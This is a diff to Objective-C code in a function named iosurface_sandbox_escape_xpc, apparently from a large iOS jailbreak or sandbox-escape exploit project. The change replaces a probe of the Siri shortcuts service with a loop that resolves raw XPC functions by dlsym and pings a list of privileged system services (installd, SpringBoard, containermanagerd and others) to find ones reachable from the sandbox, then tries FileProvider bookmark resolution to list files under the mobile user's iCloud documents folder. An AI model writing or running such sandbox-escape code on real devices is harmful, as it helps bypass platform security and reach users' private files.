@@ -49793,7 +49793,7 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
         }
 
         if (t0) {
-            log(@"JB76: EE0 all NSXPCConnection attempts failed — trying raw C XPC bypass...");
+            log(@"JB76: EE0 siriactionsd rejects — probing alternative XPC services...");
 
             typedef void *(*xpc_conn_create_fn)(const char *, void *, uint64_t);
             typedef void (*xpc_conn_resume_fn)(void *);
@@ -49801,7 +49801,6 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             typedef void *(*xpc_dict_create_fn)(const void **, const void **, size_t);
             typedef void (*xpc_dict_set_string_fn)(void *, const char *, const char *);
             typedef void (*xpc_dict_set_int64_fn)(void *, const char *, int64_t);
-            typedef void (*xpc_dict_set_data_fn)(void *, const char *, const void *, size_t);
             typedef void (*xpc_send_reply_fn)(void *, void *, void *, void (^)(void *));
             typedef const char *(*xpc_desc_fn)(void *);
             typedef void *(*xpc_type_fn)(void *);
@@ -49813,7 +49812,6 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             xpc_dict_create_fn xpc_dict_new = (xpc_dict_create_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_create");
             xpc_dict_set_string_fn xpc_dict_str = (xpc_dict_set_string_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_string");
             xpc_dict_set_int64_fn xpc_dict_i64 = (xpc_dict_set_int64_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_int64");
-            xpc_dict_set_data_fn xpc_dict_data = (xpc_dict_set_data_fn)dlsym(RTLD_DEFAULT, "xpc_dictionary_set_data");
             xpc_send_reply_fn xpc_send_wr = (xpc_send_reply_fn)dlsym(RTLD_DEFAULT, "xpc_connection_send_message_with_reply");
             xpc_desc_fn xpc_desc = (xpc_desc_fn)dlsym(RTLD_DEFAULT, "xpc_copy_description");
             xpc_type_fn xpc_typ = (xpc_type_fn)dlsym(RTLD_DEFAULT, "xpc_get_type");
@@ -49821,75 +49819,137 @@ void iosurface_sandbox_escape_xpc(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnul
             void *xpc_type_error = dlsym(RTLD_DEFAULT, "_xpc_type_error");
 
             if (xpc_c_create && xpc_c_resume && xpc_dict_new && xpc_send_wr) {
-                void *cConn = xpc_c_create("com.apple.siri.VoiceShortcuts.xpc", NULL, 0);
-                log([NSString stringWithFormat:@"JB76: EE0 C raw conn=%p", cConn]);
-                if (cConn) {
-                    __block BOOL c_interrupted = NO;
-                    __block NSString *c_event_desc = nil;
+                const char *services[] = {
+                    "com.apple.FileProvider.LocalStorage",
+                    "com.apple.FileCoordination",
+                    "com.apple.lsd.mapdb",
+                    "com.apple.iconservices",
+                    "com.apple.mobile.installd",
+                    "com.apple.springboard.services",
+                    "com.apple.frontboard.systemappservices",
+                    "com.apple.containermanagerd",
+                    "com.apple.coreservices.quarantine-resolver"
+                };
+                int svc_count = sizeof(services) / sizeof(services[0]);
+                NSMutableArray *accepted = [NSMutableArray array];
+
+                for (int si = 0; si < svc_count; si++) {
+                    void *cConn = xpc_c_create(services[si], NULL, 0);
+                    if (!cConn) {
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> NULL", si, services[si]]);
+                        continue;
+                    }
+                    __block BOOL s_interrupted = NO;
+                    __block BOOL s_got_reply = NO;
+                    __block NSString *s_reply = nil;
                     if (xpc_set_h) {
                         xpc_set_h(cConn, ^(void *ev) {
                             void *evType = xpc_typ ? xpc_typ(ev) : NULL;
-                            if (evType == xpc_type_error) c_interrupted = YES;
-                            if (xpc_desc) {
-                                const char *d = xpc_desc(ev);
-                                if (d) {
-                                    c_event_desc = [NSString stringWithUTF8String:d];
-                                    free((void *)d);
-                                }
-                            }
+                            if (evType == xpc_type_error) s_interrupted = YES;
                         });
                     }
                     xpc_c_resume(cConn);
-                    usleep(300000);
+                    usleep(200000);
 
-                    if (c_interrupted) {
-                        log([NSString stringWithFormat:@"JB76: EE0 C raw INTERRUPTED before msg: %@", c_event_desc ?: @"?"]);
-                    } else {
-                        log(@"JB76: EE0 C raw conn alive — sending 3 probe messages...");
-                        for (int mi = 0; mi < 3 && !c_interrupted; mi++) {
-                            void *msg = xpc_dict_new(NULL, NULL, 0);
-                            if (!msg) continue;
-                            if (mi == 0) {
-                                if (xpc_dict_i64) xpc_dict_i64(msg, "f", 0x77);
-                                if (xpc_dict_i64) xpc_dict_i64(msg, "i", 2);
-                                if (xpc_dict_str) xpc_dict_str(msg, "n", "resolveBookmarkData:completion:");
-                                log(@"JB76: EE0 C msg0: NSXPC-style f=0x77 i=2 n=resolve...");
-                            } else if (mi == 1) {
-                                if (xpc_dict_str) xpc_dict_str(msg, "selector", "getVoiceShortcutsWithCompletion:");
-                                if (xpc_dict_i64) xpc_dict_i64(msg, "sequence", 1);
-                                log(@"JB76: EE0 C msg1: direct selector getVoiceShortcuts...");
-                            } else {
-                                if (xpc_dict_i64) xpc_dict_i64(msg, "ping", 1);
-                                log(@"JB76: EE0 C msg2: minimal ping dict...");
-                            }
-                            __block BOOL got_reply = NO;
-                            __block NSString *replyStr = nil;
-                            dispatch_semaphore_t csem = dispatch_semaphore_create(0);
-                            xpc_send_wr(cConn, msg, NULL, ^(void *reply) {
-                                got_reply = YES;
-                                if (xpc_desc) {
-                                    const char *d = xpc_desc(reply);
-                                    if (d) {
-                                        replyStr = [NSString stringWithUTF8String:d];
-                                        free((void *)d);
-                                    }
+                    if (s_interrupted) {
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> INTERRUPTED(pre-msg)", si, services[si]]);
+                        xpc_c_cancel(cConn);
+                        continue;
+                    }
+
+                    void *msg = xpc_dict_new(NULL, NULL, 0);
+                    if (msg) {
+                        if (xpc_dict_i64) xpc_dict_i64(msg, "ping", 1);
+                        dispatch_semaphore_t ssem = dispatch_semaphore_create(0);
+                        xpc_send_wr(cConn, msg, NULL, ^(void *reply) {
+                            s_got_reply = YES;
+                            if (xpc_desc) {
+                                const char *d = xpc_desc(reply);
+                                if (d) {
+                                    s_reply = [NSString stringWithUTF8String:d];
+                                    free((void *)d);
                                 }
-                                dispatch_semaphore_signal(csem);
-                            });
-                            BOOL cT = dispatch_semaphore_wait(csem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC)) != 0;
-                            NSString *truncReply = replyStr;
-                            if (truncReply.length > 300) truncReply = [truncReply substringToIndex:300];
-                            log([NSString stringWithFormat:@"JB76: EE0 C msg%d: timeout=%d reply=%d interrupted=%d", mi, cT, got_reply, c_interrupted]);
-                            if (truncReply) {
-                                log([NSString stringWithFormat:@"JB76: EE0 C msg%d reply: %@", mi, truncReply]);
                             }
-                            usleep(200000);
+                            dispatch_semaphore_signal(ssem);
+                        });
+                        BOOL sT = dispatch_semaphore_wait(ssem, dispatch_time(DISPATCH_TIME_NOW, 3 * NSEC_PER_SEC)) != 0;
+                        NSString *status = @"?";
+                        if (s_interrupted) status = @"INTERRUPTED(on-msg)";
+                        else if (sT) status = @"TIMEOUT";
+                        else if (s_got_reply) status = @"REPLIED";
+                        NSString *replyTrunc = s_reply;
+                        if (replyTrunc.length > 200) replyTrunc = [replyTrunc substringToIndex:200];
+                        log([NSString stringWithFormat:@"JB76: EE0 svc[%d] %s -> %@ reply=%@", si, services[si], status, replyTrunc ?: @"nil"]);
+                        if (!s_interrupted && s_got_reply) {
+                            [accepted addObject:[NSString stringWithUTF8String:services[si]]];
                         }
                     }
-                    if (xpc_c_cancel) xpc_c_cancel(cConn);
+                    xpc_c_cancel(cConn);
                 }
-            } else {
-                log(@"JB76: EE0 C xpc symbols not found");
+
+                log([NSString stringWithFormat:@"JB76: EE0 accepted_services=%lu: %@", (unsigned long)accepted.count, accepted]);
+
+                log(@"JB76: --- EE0b: FileProvider direct bookmark resolve ---");
+                SEL fpGetDomains = NSSelectorFromString(@"getDomainsWithCompletionHandler:");
+                Class fpManagerClass = NSClassFromString(@"NSFileProviderManager");
+                if (fpManagerClass) {
+                    log([NSString stringWithFormat:@"JB76: EE0b NSFileProviderManager=%p", fpManagerClass]);
+                    SEL defSel = NSSelectorFromString(@"defaultManager");
+                    if ([fpManagerClass respondsToSelector:defSel]) {
+                        id defMgr = [fpManagerClass performSelector:defSel];
+                        log([NSString stringWithFormat:@"JB76: EE0b defaultManager=%@", defMgr ?: @"nil"]);
+                    } else {
+                        log(@"JB76: EE0b defaultManager not available");
+                    }
+                    SEL allDomains = NSSelectorFromString(@"getDomainsWithCompletionHandler:");
+                    if ([fpManagerClass respondsToSelector:allDomains]) {
+                        __block BOOL fpDone = NO;
+                        dispatch_semaphore_t fpSem = dispatch_semaphore_create(0);
+                        typedef void (*getDomainsFnType)(id, SEL, id);
+                        getDomainsFnType getDomainsFn = (getDomainsFnType)dlsym(RTLD_DEFAULT, "objc_msgSend");
+                        if (getDomainsFn) {
+                            void (^handler)(NSArray *, NSError *) = ^(NSArray *domains, NSError *err) {
+                                fpDone = YES;
+                                log([NSString stringWithFormat:@"JB76: EE0b domains=%lu err=%@", (unsigned long)domains.count, err]);
+                                for (NSUInteger di = 0; di < domains.count && di < 10; di++) {
+                                    id dom = domains[di];
+                                    log([NSString stringWithFormat:@"JB76: EE0b dom[%lu]=%@", (unsigned long)di, dom]);
+                                }
+                                dispatch_semaphore_signal(fpSem);
+                            };
+                            getDomainsFn(fpManagerClass, allDomains, handler);
+                            dispatch_semaphore_wait(fpSem, dispatch_time(DISPATCH_TIME_NOW, 5 * NSEC_PER_SEC));
+                            if (!fpDone) log(@"JB76: EE0b getDomains TIMEOUT");
+                        }
+                    } else {
+                        log(@"JB76: EE0b getDomainsWithCompletionHandler: not available on class");
+                    }
+
+                    NSString *testPath = @"/private/var/mobile/Library/Mobile Documents";
+                    NSURL *testURL = [NSURL fileURLWithPath:testPath];
+                    NSError *bmErr = nil;
+                    NSData *bmData = [testURL bookmarkDataWithOptions:0 includingResourceValuesForKeys:nil relativeToURL:nil error:&bmErr];
+                    log([NSString stringWithFormat:@"JB76: EE0b bookmark data=%lu err=%@", (unsigned long)bmData.length, bmErr]);
+                    if (bmData) {
+                        BOOL stale = NO;
+                        NSError *resErr = nil;
+                        NSURL *resolved = [NSURL URLByResolvingBookmarkData:bmData options:0 relativeToURL:nil bookmarkDataIsStale:&stale error:&resErr];
+                        log([NSString stringWithFormat:@"JB76: EE0b resolved=%@ stale=%d err=%@", resolved, stale, resErr]);
+                        if (resolved) {
+                            BOOL accessible = [resolved startAccessingSecurityScopedResource];
+                            log([NSString stringWithFormat:@"JB76: EE0b startAccessing=%d", accessible]);
+                            NSError *listErr = nil;
+                            NSArray *contents = [[NSFileManager defaultManager] contentsOfDirectoryAtURL:resolved includingPropertiesForKeys:nil options:0 error:&listErr];
+                            log([NSString stringWithFormat:@"JB76: EE0b listing=%lu err=%@", (unsigned long)contents.count, listErr]);
+                            for (NSUInteger ci = 0; ci < contents.count && ci < 5; ci++) {
+                                log([NSString stringWithFormat:@"JB76: EE0b item[%lu]=%@", (unsigned long)ci, [contents[ci] lastPathComponent]]);
+                            }
+                            if (accessible) [resolved stopAccessingSecurityScopedResource];
+                        }
+                    }
+                } else {
+                    log(@"JB76: EE0b NSFileProviderManager class not found");
+                }
             }
 
             results[@"verdict"] = @"XPC_FAIL_timeout";
